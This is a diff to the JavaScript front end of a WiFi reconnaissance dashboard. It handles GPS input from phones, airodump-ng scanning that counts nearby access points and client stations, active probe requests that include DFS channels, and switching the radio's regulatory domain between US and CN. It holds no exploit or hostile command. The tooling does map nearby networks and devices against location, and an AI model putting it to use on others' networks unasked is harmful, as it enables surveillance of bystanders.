+      box.innerHTML = '<div class="empty-state" style="padding:18px;">暂无 iPhone/通用来源事件；Android 周期坐标不写入此流。</div>';
+      return;
+    }
+    box.innerHTML = events.map(e => {
+      const color = e.kind === 'location' ? '#22c55e' :
+        (e.kind === 'unaccepted_owntracks_message' ? '#f59e0b' : '#38bdf8');
+      return '<div style="display:grid;grid-template-columns:145px 1fr;gap:10px;padding:9px 10px;border:1px solid var(--border);border-radius:8px;background:var(--bg3);">' +
+        '<span style="font-family:var(--font-code);font-size:11px;color:var(--text3);">' + gpsEsc(e.at || '') + '</span>' +
+        '<span style="font-size:12px;line-height:1.65;color:var(--text2);"><i style="display:inline-block;width:7px;height:7px;border-radius:50%;background:' + color + ';margin-right:7px;"></i>' +
+        gpsEventText(e) + (e.remote ? ' <span style="color:var(--text3);">· ' + gpsEsc(e.remote) + '</span>' : '') + '</span></div>';
+    }).join('');
+  } catch (err) {
+    box.innerHTML = '<div class="empty-state">事件读取失败：' + gpsEsc(err) + '</div>';
+  }
+}
+
+async function refreshGps() {
+  const grid = document.getElementById('gps-source-grid');
+  if (!grid) return;
+  let d;
+  try {
+    d = await (await fetch('/api/location', {cache: 'no-store'})).json();
+  } catch (err) {
+    const dot = document.getElementById('gps-active-dot');
+    if (dot) dot.style.background = '#ef4444';
+    const src = document.getElementById('gps-active-source');
+    if (src) src.textContent = '定位接口不可用';
+    const coords = document.getElementById('gps-active-coords');
+    if (coords) coords.textContent = String(err);
+    return;
+  }
+
+  const sources = d.sources || [];
+  const activeView = sources.find(s => s.active) || null;
+  const active = (d.active && (d.active.lat !== null && d.active.lat !== undefined))
+    ? d.active
+    : ((d.lat !== null && d.lat !== undefined) ? d : (activeView || {}));
+  const dotColor = activeView ? gpsDotColor(activeView.status) : '#475569';
+
+  const dot = document.getElementById('gps-active-dot');
+  dot.style.background = dotColor;
+  dot.style.boxShadow = '0 0 0 4px ' + dotColor + '22, 0 0 14px ' + dotColor + '88';
+  document.getElementById('gps-active-source').textContent =
+    active.lat !== null && active.lat !== undefined ?
+      (activeView ? activeView.label : (d.active_source || active.source || '当前坐标')) : '等待坐标';
+  document.getElementById('gps-active-badge').textContent = activeView ? activeView.status_text : 'NO FIX';
+  document.getElementById('gps-active-badge').style.color = dotColor;
+  document.getElementById('gps-active-badge').style.background = dotColor + '22';
+  document.getElementById('gps-active-coords').textContent = gpsCoord(active.lat, active.lon);
+
+  const meta = [];
+  if (active.accuracy !== null && active.accuracy !== undefined) meta.push('精度 ±' + Math.round(active.accuracy) + 'm');
+  if (active.alt !== null && active.alt !== undefined) meta.push('高度 ' + Math.round(active.alt) + 'm');
+  if (active.updated_at) meta.push('坐标时间 ' + active.updated_at);
+  if (activeView && activeView.age_sec !== null) meta.push(gpsAge(activeView.age_sec));
+  if (activeView && activeView.remote) meta.push('IP ' + activeView.remote);
+  document.getElementById('gps-active-meta').innerHTML = meta.length ? meta.map(gpsEsc).join(' · ') : '尚未收到有效坐标';
+
+  const fallbackMin = Math.round((d.fallback_sec || 900) / 60);
+  document.getElementById('gps-priority').innerHTML = [
+    ['1', 'iPhone / OwnTracks', 100],
+    ['2', 'Android / GPSLogger', 50],
+    ['3', '其他通用来源', 10]
+  ].map(([n, name]) =>
+    '<div style="display:flex;align-items:center;gap:9px;"><span style="width:20px;height:20px;border-radius:50%;background:rgba(34,211,238,0.16);color:#22d3ee;display:inline-flex;align-items:center;justify-content:center;font-size:11px;font-weight:700;">' + n + '</span><span>' + name + '</span></div>'
+  ).join('') + '<div style="color:var(--text3);font-size:12px;line-height:1.7;">iPhone 有有效坐标时优先采用；超过 ' + fallbackMin + ' 分钟未更新且 Android 仍新鲜时，临时使用 Android，iPhone 恢复后自动切回。</div>';
+
+  let reason = '当前按来源优先级自动选择。';
+  if (d.selection_reason === 'fresh_fallback') reason = 'iPhone 坐标已超过跌落阈值，当前临时采用新鲜的 Android 坐标；iPhone 恢复上报后会自动切回。';
+  if (d.selection_reason === 'stale_last_known') reason = '所有来源都超过新鲜阈值，当前保留优先级最高的最后已知坐标用于扫描标记。';
+  if (d.selection_reason === 'locked') reason = '当前为手动锁定来源；即使坐标超过自动跌落时间，也继续使用该来源最后已知位置。切回自动后恢复 iPhone 优先策略。';
+  if (d.selection_reason === 'no_location') reason = '还没有任何手机上报有效坐标。';
+  document.getElementById('gps-reason').textContent = reason;
+
+  const mode = d.selection_mode || 'priority';
+  const hasIphone = sources.some(s => s.key === 'owntracks' && s.lat !== null);
+  const hasAndroid = sources.some(s => s.key === 'gpslogger' && s.lat !== null);
+  const modeDefs = [
+    {key: 'priority', label: '自动：iPhone 优先', color: '#22d3ee', disabled: false},
+    {key: 'lock:owntracks', label: '锁定 iPhone', color: '#22c55e', disabled: !hasIphone},
+    {key: 'lock:gpslogger', label: '锁定 Android', color: '#38bdf8', disabled: !hasAndroid}
+  ];
+  document.getElementById('gps-mode-buttons').innerHTML = modeDefs.map(m => {
+    const selected = mode === m.key;
+    const bg = selected ? m.color : 'var(--bg2)';
+    const fg = selected ? '#06121a' : 'var(--text2)';
+    return '<button class="btn btn-sm" ' + (m.disabled ? 'disabled title="该来源尚无有效坐标"' : '') +
+      ' onclick="setGpsMode(\'' + m.key + '\')" style="border:1px solid ' + (selected ? m.color : 'var(--border)') +
+      ';background:' + bg + ';color:' + fg + ';font-weight:' + (selected ? '700' : '500') + ';">' + m.label + '</button>';
+  }).join('');
+
+  grid.innerHTML = sources.map(s => {
+    const color = gpsDotColor(s.status);
+    const border = s.active ? '1px solid ' + color + '88;box-shadow:0 0 0 1px ' + color + '22 inset;' : '1px solid var(--border);';
+    const rows = [];
+    if (s.lat !== null && s.lat !== undefined) {
+      rows.push('<div style="font-family:var(--font-code);font-size:13px;color:var(--text);">' + gpsCoord(s.lat, s.lon) + '</div>');
+      const parts = [];
+      if (s.accuracy !== null && s.accuracy !== undefined) parts.push('±' + Math.round(s.accuracy) + 'm');
+      if (s.alt !== null && s.alt !== undefined) parts.push('高度 ' + Math.round(s.alt) + 'm');
+      if (s.age_sec !== null) parts.push(gpsAge(s.age_sec));
+      if (parts.length) rows.push('<div>' + parts.map(gpsEsc).join(' · ') + '</div>');
+    } else {
+      rows.push('<div style="color:var(--text3);">暂无坐标</div>');
+    }
+    const foot = [];
+    if (s.last_seen_at) foot.push('消息 ' + s.last_seen_at);
+    if (s.count) foot.push('坐标包 ' + s.count);
+    if (s.remote) foot.push(s.remote);
+    if (s.tracker_id) foot.push('tid ' + gpsShortId(s.tracker_id));
+    if (s.device_id) foot.push('dev ' + gpsShortId(s.device_id));
+    if (s.last_msg_type) foot.push('type=' + s.last_msg_type);
+    if (s.last_trigger) foot.push('t=' + s.last_trigger);
+    if (s.monitoring_mode !== '' && s.monitoring_mode !== null && s.monitoring_mode !== undefined) foot.push('m=' + s.monitoring_mode);
+    return '<div style="' + border + 'border-radius:12px;padding:14px;background:var(--bg3);">' +
+      '<div style="display:flex;align-items:center;gap:9px;margin-bottom:10px;">' +
+      '<span style="width:11px;height:11px;border-radius:50%;background:' + color + ';box-shadow:0 0 0 4px ' + color + '1f;"></span>' +
+      '<b style="font-size:14px;">' + gpsEsc(s.label) + '</b>' +
+      (s.active ? '<span class="badge" style="margin-left:auto;background:' + color + '22;color:' + color + ';">采用中</span>' :
+        '<span class="badge" style="margin-left:auto;background:rgba(148,163,184,0.14);color:var(--text2);">' + gpsEsc(s.status_text) + '</span>') +
+      '</div>' +
+      '<div style="display:flex;flex-direction:column;gap:6px;font-size:12px;color:var(--text2);line-height:1.6;">' +
+      rows.join('') +
+      (foot.length ? '<div style="color:var(--text3);font-size:11px;word-break:break-all;">' + foot.map(gpsEsc).join(' · ') + '</div>' : '') +
+      '</div></div>';
+  }).join('');
+
+  const ep = document.getElementById('gps-endpoint');
+  if (ep) ep.textContent = window.location.origin + '/api/location';
+  const ingestOn = d.direct_ingest_enabled !== false;
+  const toggle = document.getElementById('direct-ingest-toggle');
+  const ingestLabel = document.getElementById('direct-ingest-label');
+  const endpointBox = document.getElementById('gps-endpoint-box');
+  const ingestMsg = document.getElementById('direct-ingest-msg');
+  if (toggle && document.activeElement !== toggle) toggle.checked = ingestOn;
+  if (ingestLabel) {
+    ingestLabel.textContent = ingestOn ? '开启' : '关闭';
+    ingestLabel.style.color = ingestOn ? '#22c55e' : '#f59e0b';
+  }
+  if (endpointBox) endpointBox.style.opacity = ingestOn ? '1' : '.45';
+  if (ingestMsg) {
+    ingestMsg.textContent = ingestOn
+      ? '设备可直接填写上方局域网地址；在线报文由 Pi 转发 FTW。'
+      : '直报已关闭：Pi 不接收手机 POST，仅展示从 FTW 拉取的中心状态。';
+    ingestMsg.style.color = ingestOn ? 'var(--text3)' : '#f59e0b';
+  }
+  refreshGpsEvents();
+  refreshEdgeSync();
+}
+
+function edgeDot(id, state, ok) {
+  const el = document.getElementById(id);
+  if (!el) return;
+  let color = 'var(--text3)';
+  if (state === 'disabled') color = '#475569';
+  else if (ok === true || state === 'ok') color = '#22c55e';
+  else if (state === 'error' || ok === false) color = '#ef4444';
+  el.style.background = color;
+  el.style.boxShadow = '0 0 0 4px ' + color + '22';
+}
+
+function edgeFmtTs(ts) {
+  if (!ts) return '—';
+  try { return new Date(ts * 1000).toLocaleString('zh-CN', {hour12:false}); } catch (_) { return '—'; }
+}
+
+function edgeSetLink(id, url) {
+  const a = document.getElementById(id);
+  if (!a) return;
+  if (url) {
+    a.href = url;
+    a.style.pointerEvents = 'auto';
+    a.style.opacity = '1';
+  } else {
+    a.removeAttribute('href');
+    a.style.pointerEvents = 'none';
+    a.style.opacity = '.45';
+  }
+}
+
+async function refreshEdgeSync() {
+  try {
+    const s = await (await fetch('/api/edge-sync', {cache:'no-store'})).json();
+    const lan = s.lan || {};
+    const wan = s.wan || {};
+    edgeDot('edge-lan-dot', lan.state, lan.ok);
+    edgeDot('edge-wan-dot', wan.state, wan.ok);
+
+    const successFresh = s.last_success_ts && (!s.last_error_ts || s.last_success_ts >= s.last_error_ts);
+    const syncState = !s.running && s.agent_state === 'not_installed' ? '未安装' :
+      (s.last_error && !successFresh ? '异常/重试中' : (s.last_success_ts ? '已同步' : '启动中'));
+    edgeDot('edge-sync-dot', successFresh ? 'ok' : (s.last_error ? 'error' : 'unknown'), successFresh);
+    const text = document.getElementById('edge-sync-text');
+    if (text) text.textContent = syncState;
+
+    const meta = document.getElementById('edge-sync-meta');
+    if (meta) {
+      const rows = [
+        'GPS 游标 ' + (s.gps_cursor ?? 0) + (s.gps_max_id ? ' / ' + s.gps_max_id : ''),
+        '待传 GPS ' + (s.gps_pending ?? '—'),
+        '待传扫描 ' + (s.scans_pending ?? '—'),
+        '最后成功 ' + edgeFmtTs(s.last_success_ts),
+        s.active_endpoint ? '活动链路 ' + s.active_endpoint : '',
+        s.last_error ? '<span style="color:#fbbf24;">' + gpsEsc(s.last_error) + '</span>' : ''
+      ].filter(Boolean);
+      meta.innerHTML = rows.join(' · ');
+    }
+    edgeSetLink('edge-lan-link', s.center_lan_url);
+    edgeSetLink('edge-wan-link', s.center_wan_url);
+  } catch (err) {
+    const meta = document.getElementById('edge-sync-meta');
+    if (meta) meta.textContent = '同步状态读取失败：' + err;
+  }
+}
+
+async function setGpsMode(mode) {
+  try {
+    const resp = await fetch('/api/location/selection', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({mode})
+    });
+    if (!resp.ok) {
+      let detail = '切换失败';
+      try { detail = (await resp.json()).detail || detail; } catch (_) {}
+      const reason = document.getElementById('gps-reason');
+      if (reason) reason.textContent = detail;
+    }
+  } catch (err) {
+    const reason = document.getElementById('gps-reason');
+    if (reason) reason.textContent = '切换选择模式失败：' + err;
+  }
+  refreshGps();
+}
+
+async function setDirectIngest(enabled) {
+  const toggle = document.getElementById('direct-ingest-toggle');
+  const msg = document.getElementById('direct-ingest-msg');
+  if (toggle) toggle.disabled = true;
+  if (msg) {
+    msg.textContent = enabled ? '正在开启 Pi 局域网上报入口…' : '正在关闭 Pi 局域网上报入口…';
+    msg.style.color = 'var(--text3)';
+  }
+  try {
+    const resp = await fetch('/api/location/ingest-settings', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({enabled: !!enabled})
+    });
+    if (!resp.ok) {
+      let detail = '设置失败';
+      try { detail = (await resp.json()).detail || detail; } catch (_) {}
+      throw new Error(detail);
+    }
+    await refreshGps();
+  } catch (err) {
+    if (msg) {
+      msg.textContent = '切换失败：' + err.message;
+      msg.style.color = '#ef4444';
+    }
+    if (toggle) toggle.checked = !enabled;
+  } finally {
+    if (toggle) toggle.disabled = false;
+  }
+}
+
+setInterval(() => {
+  if (document.getElementById('panel-gps')?.classList.contains('active')) refreshGps();
+}, 3000);
 
 // ---- 扫描 ----
 let isScanning = false;
@@ -3816,6 +6179,119 @@ async function continueScan() {
   await startScan(true);
 }
 
+function setScanBand(label, detail) {
+  const el = document.getElementById('scan-band');
+  if (!el) return;
+  el.textContent = label || 'SCAN IDLE';
+  el.title = detail || '';
+}
+
+let currentRegdomain = '';
+
+function setRegButtonDisabled(disabled) {
+  const btn = document.getElementById('reg-btn');
+  if (btn) btn.disabled = !!disabled;
+}
+
+async function refreshRegdomain() {
+  const btn = document.getElementById('reg-btn');
+  const label = document.getElementById('reg-label');
+  try {
+    const d = await (await fetch('/api/regdomain', {cache: 'no-store'})).json();
+    currentRegdomain = d.country || '';
+    const b = d.bands || {};
+    if (btn) {
+      btn.textContent = 'REG ' + (currentRegdomain || '?');
+      btn.title = '当前 ' + (currentRegdomain || '未知') +
+        ' · 2.4G ' + (b.bg || '?') + ' · 5G ' + (b.a || '?') +
+        '；点击切换 US / CN';
+    }
+    if (label) {
+      label.textContent = '当前频域：' + (currentRegdomain || 'UNKNOWN');
+      label.title = '2.4G ' + (b.bg || '?') + ' · 5G ' + (b.a || '?') +
+        '；点击右侧 REG 按钮切换';
+      label.style.color = currentRegdomain === 'CN' ? '#4ade80' : '#c084fc';
+    }
+  } catch (e) {
+    if (btn) { btn.textContent = 'REG ?'; btn.title = '读取 regulatory 失败'; }
+    if (label) { label.textContent = '当前频域：UNKNOWN'; label.title = '读取 regulatory 失败'; }
+  }
+}
+
+async function refreshRadar() {
+  const badge = document.getElementById('radar-label');
+  const lab = document.getElementById('radar-lab');
+  try {
+    const d = await (await fetch('/api/radar/status', {cache: 'no-store'})).json();
+    let text = 'RADAR: --';
+    let color = '#fbbf24';
+    let detail = '';
+    if (!d.ok) {
+      text = 'RADAR: 读取失败';
+      color = '#f87171';
+      detail = d.error || '无法读取 wiphy / dmesg';
+    } else if (d.triggered) {
+      text = 'RADAR: 事件 ' + d.events.length;
+      color = '#f87171';
+      detail = '最近雷达事件：\n' + d.events.join('\n');
+    } else if (!d.supported) {
+      text = 'RADAR: 不支持';
+      color = '#94a3b8';
+      detail = d.monitor + ' / ' + (d.phy || '?') + ' 未上报 radar detection 信道';
+    } else {
+      text = 'RADAR: 支持 · ' + d.count + ' DFS';
+      if (d.current_is_dfs) text += ' · 当前 CH' + d.current_channel + ' DFS';
+      detail = d.monitor + ' / ' + d.phy + ' 支持 ' + d.count + ' 个 radar detection 信道\n' +
+        d.channels.join(', ') + '\n当前信道：' + (d.current_channel == null ? '未知' : 'CH' + d.current_channel) +
+        (d.current_is_dfs ? '（DFS）' : '（非 DFS）') + '\n最近雷达事件：未发现';
+    }
+    if (badge) {
+      badge.textContent = text;
+      badge.style.color = color;
+      badge.title = detail;
+    }
+    if (lab) {
+      lab.innerHTML = '<b style="color:' + color + ';">' + escapeHtml(text) + '</b>' +
+        '<br><span style="color:var(--text3);">' + escapeHtml(detail).replace(/\n/g, '<br>') + '</span>';
+    }
+  } catch (e) {
+    if (badge) { badge.textContent = 'RADAR: 读取失败'; badge.style.color = '#f87171'; badge.title = String(e); }
+    if (lab) { lab.textContent = '雷达检测：读取失败 · ' + e; }
+  }
+}
+
+async function toggleRegdomain() {
+  if (isScanning) {
+    document.getElementById('scan-info').textContent = '扫描进行中，先停止扫描再切 regulatory';
+    return;
+  }
+  const target = currentRegdomain === 'CN' ? 'US' : 'CN';
+  setRegButtonDisabled(true);
+  try {
+    const resp = await fetch('/api/regdomain', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({country: target})
+    });
+    const d = await resp.json().catch(() => ({}));
+    if (!resp.ok || !d.ok) {
+      document.getElementById('scan-info').textContent =
+        '切换 ' + target + ' 失败：' + (d.error || ('HTTP ' + resp.status));
+      await refreshRegdomain();
+      return;
+    }
+    await refreshRegdomain();
+    await refreshRadar();
+    document.getElementById('scan-info').textContent =
+      'Regulatory 已切到 ' + (d.country || target) +
+      ' · 2.4G ' + (d.bands?.bg || '') + ' · 5G ' + (d.bands?.a || '');
+  } catch (e) {
+    document.getElementById('scan-info').textContent = '切换 regulatory 失败：' + e;
+  } finally {
+    setRegButtonDisabled(false);
+  }
+}
+
 async function startScan(continuous) {
   isScanning = true;
   scanStopping = false;
@@ -3826,6 +6302,8 @@ async function startScan(continuous) {
   btn.textContent = '停止扫描';
   btn.className = 'btn btn-danger';
   cont.disabled = true;
+  setRegButtonDisabled(true);
+  setScanBand('SCAN STARTING', '正在启动 airodump-ng');
   document.getElementById('scan-info').textContent = continuous ? '持续扫描中（不停），每 15 秒自动保存；点「停止扫描」做最终保存' : '扫描一次，完成后自动写入资源库';
   document.getElementById('scan-status').className = 'status-box status-running';
   document.getElementById('scan-status').innerHTML = '<span class="spinner"></span> ' + (continuous ? '正在继续扫描（保留已有结果，每 15 秒自动保存）...' : '正在扫描周围 WiFi...');
@@ -3863,7 +6341,133 @@ async function stopScan() {
   btn.textContent = '扫描一次（45 秒）';
   btn.className = 'btn btn-primary';
   cont.disabled = false;
+  setRegButtonDisabled(false);
   document.getElementById('scan-info').textContent = '已停止，正在做最终保存并写入资源库...';
+  setScanBand('SCAN STOPPING', '等待 airodump-ng 收尾并写最终文件');
+}
+
+// ---- 主动 Probe ----
+function toggleProbeSwitch() {
+  const t = document.getElementById('probe-toggle');
+  if (!t) return;
+  if (t.checked) {
+    startActiveProbe();
+  } else if (probePoller) {
+    // 只是关掉开关，不中断已经在跑的这一轮；结果仍会显示
+  }
+}
+
+async function startActiveProbe() {
+  if (isScanning) {
+    toast('先停止扫描，再做主动 Probe（同一块网卡不能同时跳频抓包和发射）', 'warn');
+    const t = document.getElementById('probe-toggle');
+    if (t) t.checked = false;
+    return;
+  }
+  const input = document.getElementById('probe-ssid');
+  const ssids = (input.value || '').split(/[,，]/).map(s => s.trim()).filter(Boolean).slice(0, 8);
+  const btn = document.getElementById('probe-btn');
+  const toggle = document.getElementById('probe-toggle');
+  if (btn) btn.disabled = true;
+  if (toggle) toggle.checked = true;
+  let resp;
+  try {
+    resp = await fetch('/api/probe/start', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({ssids: ssids})
+    });
+  } catch (e) {
+    if (btn) btn.disabled = false;
+    if (toggle) toggle.checked = false;
+    toast('主动 Probe 请求失败：' + e, 'error');
+    return;
+  }
+  const data = await resp.json().catch(() => ({}));
+  if (!resp.ok) {
+    if (btn) btn.disabled = false;
+    if (toggle) toggle.checked = false;
+    toast(data.detail || data.error || '主动 Probe 启动失败', 'error');
+    return;
+  }
+  document.getElementById('probe-card').style.display = 'block';
+  document.getElementById('probe-count').textContent = '0 个响应';
+  document.getElementById('probe-status').innerHTML = '<span class="spinner"></span> 正在逐信道发送 Probe Request...';
+  document.getElementById('probe-summary').textContent = '目标：' + (data.targets || ['<broadcast>']).join(' / ');
+  document.getElementById('probe-results').innerHTML = '';
+  document.getElementById('probe-info').textContent = '主动探测中，约 30–60 秒';
+  if (probePoller) clearInterval(probePoller);
+  probePoller = setInterval(pollProbe, 1000);
+  pollProbe();
+}
+
+async function pollProbe() {
+  let data = {};
+  try {
+    const resp = await fetch('/api/probe/status');
+    data = await resp.json();
+  } catch (e) {
+    return;
+  }
+  renderProbe(data);
+  if (data.status === 'done' || data.status === 'error') {
+    if (probePoller) clearInterval(probePoller);
+    probePoller = null;
+    const btn = document.getElementById('probe-btn');
+    if (btn) btn.disabled = false;
+    const toggle = document.getElementById('probe-toggle');
+    if (toggle) toggle.checked = false;
+    document.getElementById('probe-info').textContent = data.status === 'done'
+      ? ('完成：' + (data.responses || []).length + ' 个响应 / ' + (data.seconds || data.elapsed || 0) + ' 秒')
+      : ('失败：' + (data.error || '未知错误'));
+  }
+}
+
+function renderProbe(data) {
+  if (!data || !data.status) return;
+  const statusEl = document.getElementById('probe-status');
+  const summaryEl = document.getElementById('probe-summary');
+  const resultsEl = document.getElementById('probe-results');
+  const countEl = document.getElementById('probe-count');
+  const responses = data.responses || [];
+  countEl.textContent = responses.length + ' 个响应';
+  const statusMap = {
+    starting: '准备中...', running: '正在主动探测...', done: '已完成', error: '失败'
+  };
+  const statusText = statusMap[data.status] || data.status;
+  if (data.status === 'error') {
+    statusEl.innerHTML = '<span style="color:#f87171;">' + esc(statusText + '：' + (data.error || '未知错误')) + '</span>';
+  } else if (data.status === 'done') {
+    statusEl.innerHTML = '<span style="color:#4ade80;">已完成：' + responses.length + ' 个 Probe Response</span>';
+  } else {
+    statusEl.innerHTML = '<span class="spinner"></span> ' + esc(statusText);
+  }
+  const channels = data.channels || [];
+  const skipped = data.skipped || [];
+  const disabled = data.disabled || [];
+  const dfs = data.dfs || [];
+  let summary = '已发射 ' + (data.sent || 0) + ' 帧 · 主动信道 ' + channels.length + ' 个';
+  if (channels.length) summary += '：' + channels.join(', ');
+  summary += ' · 用时 ' + (data.seconds || data.elapsed || 0) + ' 秒';
+  if (dfs.length) summary += ' · DFS 已纳入：' + dfs.join(', ');
+  if (disabled.length) summary += ' · disabled：' + disabled.join(', ');
+  if (skipped.length) summary += ' · 跳过 no-IR：' + skipped.map(x => x.channel).join(', ');
+  summaryEl.textContent = summary;
+  if (!responses.length) {
+    resultsEl.innerHTML = '<div class="empty-state" style="padding:18px;"><div>' +
+      (data.status === 'done' ? '没有收到 Probe Response' : '等待响应...') + '</div></div>';
+    return;
+  }
+  let html = '<table><thead><tr><th>BSSID</th><th>SSID</th><th>信道</th><th>RSSI</th></tr></thead><tbody>';
+  responses.forEach(r => {
+    const ssid = r.hidden ? '<span style="color:var(--text3);">（隐藏/空 SSID）</span>' : esc(r.ssid || '');
+    const rssi = (r.rssi === null || r.rssi === undefined) ? '--' : (r.rssi + ' dBm');
+    html += '<tr><td style="font-family:var(--font-code);font-size:12px;">' + esc(r.bssid) + '</td>'
+      + '<td>' + ssid + '</td><td>' + esc(String(r.channel || '')) + '</td>'
+      + '<td style="font-family:var(--font-code);font-size:12px;">' + esc(rssi) + '</td></tr>';
+  });
+  html += '</tbody></table>';
+  resultsEl.innerHTML = html;
 }
 
 function toggleScanHistory() {
@@ -3895,13 +6499,15 @@ async function loadScanHistory() {
         + '<div style="display:flex;align-items:center;gap:10px;flex-wrap:wrap;">'
         + '<span style="font-family:var(--font-code);font-size:12px;color:var(--text);">' + esc(timeInfo) + '</span>'
         + '<span class="badge badge-blue">' + s.ap_count + ' AP</span>'
+        + '<span class="badge" style="background:rgba(99,102,241,0.15);color:#818cf8;font-size:10px;">' + (s.station_count || 0) + ' STA</span>'
         + '<span class="badge" style="background:rgba(34,197,94,0.15);color:#4ade80;font-size:10px;">' + (s.duration || 0) + ' 秒</span>'
         + statusBadge
+        + (s.error ? '<span style="color:#f87171;font-size:10px;" title="' + esc(s.error) + '">' + esc(s.error) + '</span>' : '')
         + (idText ? '<span style="font-family:var(--font-code);font-size:10px;color:var(--text3);">#' + esc(idText) + '</span>' : '')
         + '<span style="color:var(--text3);font-size:11px;">' + s.size_kb + 'KB</span>'
         + '</div>'
         + '<div style="display:flex;gap:8px;">'
-        + (s.status === 'running' ? '<button class="btn btn-sm btn-ghost" disabled>运行中</button>' : '<button class="btn btn-sm btn-primary" onclick="loadScan(\'' + s.filename + '\')">加载</button>')
+        + (s.status === 'running' || s.status === 'error' ? '<button class="btn btn-sm btn-ghost" disabled>' + (s.status === 'error' ? '不可加载' : '运行中') + '</button>' : '<button class="btn btn-sm btn-primary" onclick="loadScan(\'' + s.filename + '\')">加载</button>')
         + '<button class="btn btn-sm btn-ghost" onclick="deleteScan(\'' + s.filename + '\')" style="color:var(--red)">删除</button>'
         + '</div></div>';
     });
@@ -3917,6 +6523,7 @@ async function loadScan(filename) {
   if (data.ok) {
     scanStartedAtFloor = 0;
     scanStopping = false;
+    setScanBand('SCAN HISTORY', '已加载历史扫描文件');
     await pollScan();
     document.getElementById('scan-history').style.display = 'none';
   } else {
@@ -3933,6 +6540,9 @@ async function deleteScan(filename) {
 async function pollScan() {
   const r = await fetch('/api/scan/status', {cache: 'no-store'});
   const data = await r.json();
+  const refreshSec = Number(data.refresh_interval || 2);
+  const refreshEl = document.getElementById('ap-refresh-sec');
+  if (refreshEl) refreshEl.textContent = refreshSec;
   // 记录上一轮的 started_at 作为水位，丢弃更早的迟到/缓存响应
   if (scanStartedAtFloor && (data.started_at || 0) <= scanStartedAtFloor) return;
   if (data.status === 'scanning') {
@@ -3940,6 +6550,10 @@ async function pollScan() {
     const apCount = data.aps ? data.aps.length : 0;
     const sid = data.scan_id ? ' · #' + data.scan_id : '';
     const saved = data.last_autosave_at ? ' · 自动保存 ' + data.last_autosave_at : '';
+    const bandLabel = data.band_label || (data.band === 'a' ? 'SCAN 5G' : data.band === 'bg' ? 'SCAN 2.4G' : 'SCAN STARTING');
+    const bandText = bandLabel + (data.band_channels ? (' · ' + data.band_channels) : '');
+    const bandDetail = [data.band_channels, data.band_duration ? ('本段 ' + data.band_duration + ' 秒') : ''].filter(Boolean).join(' · ');
+    setScanBand(bandText, bandDetail);
     document.getElementById('scan-info').textContent = '已扫描 ' + elapsed + ' 秒 / 发现 ' + apCount + ' 个 AP' + sid + saved + (data.continuous ? ' · 持续模式（每 15 秒覆盖保存，点停止做最终保存）' : '（实时刷新）');
     // 详情展开时不要重建整张表，否则轮询会把它关掉/跳走
     if (data.aps && data.aps.length && !openDetailBssid) renderAPs(data.aps);
@@ -3949,12 +6563,14 @@ async function pollScan() {
     isScanning = false;
     scanContinuous = false;
     scanStopping = false;
+    setScanBand('SCAN DONE', '本次扫描已结束');
     const btn = document.getElementById('scan-btn');
     btn.disabled = false;
     btn.textContent = '扫描一次（45 秒）';
     btn.className = 'btn btn-primary';
     const cont = document.getElementById('scan-cont-btn');
     if (cont) cont.disabled = false;
+    setRegButtonDisabled(false);
     renderAPs(data.aps);
     renderUnassociated(data.unassociated || []);
     if (data.source === 'loaded') {
@@ -3971,12 +6587,14 @@ async function pollScan() {
     isScanning = false;
     scanContinuous = false;
     scanStopping = false;
+    setScanBand('SCAN ERROR', data.error || '');
     const btn = document.getElementById('scan-btn');
     btn.disabled = false;
     btn.textContent = '扫描一次（45 秒）';
     btn.className = 'btn btn-primary';
     const cont = document.getElementById('scan-cont-btn');
     if (cont) cont.disabled = false;
+    setRegButtonDisabled(false);
     document.getElementById('scan-status').className = 'status-box status-failed';
     document.getElementById('scan-status').textContent = '扫描失败 #' + (data.scan_id || '') + ': ' + (data.error || '');
     renderUnassociated([]);
@@ -3992,6 +6610,17 @@ function fmtDur(sec) {
 
 function esc(s) {
   return String(s === null || s === undefined ? '' : s).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+}
+
+function toast(message, type) {
+  const el = document.createElement('div');
+  const color = type === 'error' ? '#ef4444' : type === 'warn' ? '#eab308' : '#22c55e';
+  el.textContent = String(message || '');
+  el.style.cssText = 'position:fixed;right:24px;bottom:24px;z-index:9999;max-width:min(420px,80vw);'
+    + 'padding:11px 15px;border-radius:10px;background:rgba(15,23,42,0.96);color:#e5e7eb;'
+    + 'border:1px solid ' + color + ';box-shadow:0 8px 28px rgba(0,0,0,0.35);font-size:13px;line-height:1.5;';
+  document.body.appendChild(el);
+  setTimeout(() => { try { el.remove(); } catch (e) {} }, 3200);
 }
 
 // ---- WiFi 资源库 ----
@@ -4634,9 +7263,14 @@ function buildOverviewData() {
 }
 
 function overviewEdgeSvg(from, g, kind, bend) {
-  const angle = Math.atan2(from.y - g.cy, from.x - g.cx);
-  const ex = g.cx + Math.cos(angle) * g.rx * 0.92;
-  const ey = g.cy + Math.sin(angle) * g.ry * 0.92;
+  // 肚子是圆角矩形：从设备中心向矩形边界求交，不能再用椭圆半径
+  const dx = from.x - g.cx;
+  const dy = from.y - g.cy;
+  const ax = Math.max(Math.abs(dx), 0.0001);
+  const ay = Math.max(Math.abs(dy), 0.0001);
+  const t = Math.min(Math.max(4, g.rx - 3) / ax, Math.max(4, g.ry - 3) / ay);
+  const ex = g.cx + dx * t;
+  const ey = g.cy + dy * t;
   const color = kind === 'history' ? '#3b82f6' : '#eab308';
   const dash = kind === 'history' ? 'stroke-dasharray="6 4"' : 'stroke-dasharray="3 4"';
   const marker = kind === 'probe' ? ' marker-end="url(#ovProbeArrow)"' : '';
@@ -4697,8 +7331,9 @@ function renderOverviewMap() {
     g.cx = cellW * (c + 0.5);
     g.cy = top + r * cellH + 90;
     const k = Math.min(g.a, 7);
-    g.rx = 95 + k * 9;
-    g.ry = 58 + k * 5;
+    // 圆角矩形而不是椭圆：同样容纳名字/类型/客户端，但横向和纵向都不浪费
+    g.rx = Math.min(136, cellW / 2 - 22);
+    g.ry = 76 + Math.min(k, 4) * 3;
   });
 
   const outer = data.devices.filter(d => !d.currentGroup);
@@ -4771,6 +7406,12 @@ function renderOverviewMap() {
   svg += '<defs>'
     + '<pattern id="ovGrid" width="40" height="40" patternUnits="userSpaceOnUse">'
